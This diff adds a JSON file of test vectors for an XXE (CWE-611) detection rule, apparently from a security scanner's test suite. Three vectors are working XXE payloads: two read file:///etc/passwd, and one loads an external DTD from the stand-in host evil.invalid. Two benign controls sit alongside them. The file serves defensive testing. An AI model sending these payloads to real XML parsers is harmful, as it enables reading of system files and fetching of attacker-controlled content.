@@ -1,0 +1,48 @@
+{
+  "$schema": "./vectors.schema.json",
+  "rule": "xxe",
+  "cwe": "CWE-611",
+  "about": "XML parsers with external entities enabled: XML declaring SYSTEM/PUBLIC or parameter entities (raw or wrapped) is an exploit; untrusted XML without external entities is vulnerable; static XML is safe.",
+  "vectors": [
+    {
+      "id": "xxe-system-entity",
+      "about": "DOCTYPE with SYSTEM file:// entity",
+      "sink": "xml",
+      "document": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+      "input": "<!DOCTYPE r [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+      "expect": "exploit"
+    },
+    {
+      "id": "xxe-parameter-entity",
+      "about": "External parameter entity DTD",
+      "sink": "xml",
+      "document": "<!DOCTYPE r [<!ENTITY % p SYSTEM \"http://evil.invalid/a.dtd\"> %p;]><r/>",
+      "input": "<!DOCTYPE r [<!ENTITY % p SYSTEM \"http://evil.invalid/a.dtd\"> %p;]><r/>",
+      "expect": "exploit"
+    },
+    {
+      "id": "xxe-wrapped-envelope",
+      "about": "Attacker XXE wrapped inside server XML envelope",
+      "sink": "xml",
+      "document": "<envelope><!DOCTYPE a [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r></envelope>",
+      "input": "<!DOCTYPE a [<!ENTITY x SYSTEM \"file:///etc/passwd\">]><r>&x;</r>",
+      "expect": "exploit"
+    },
+    {
+      "id": "xxe-benign-untrusted-xml",
+      "about": "Plain request XML reaching unsafe parser",
+      "sink": "xml",
+      "document": "<order><item>book</item></order>",
+      "input": "<order><item>book</item></order>",
+      "expect": "vulnerable"
+    },
+    {
+      "id": "xxe-static-xml-safe",
+      "about": "Static XML unrelated to request input",
+      "sink": "xml",
+      "document": "<status>ok</status>",
+      "input": "alice",
+      "expect": "none"
+    }
+  ]
+}
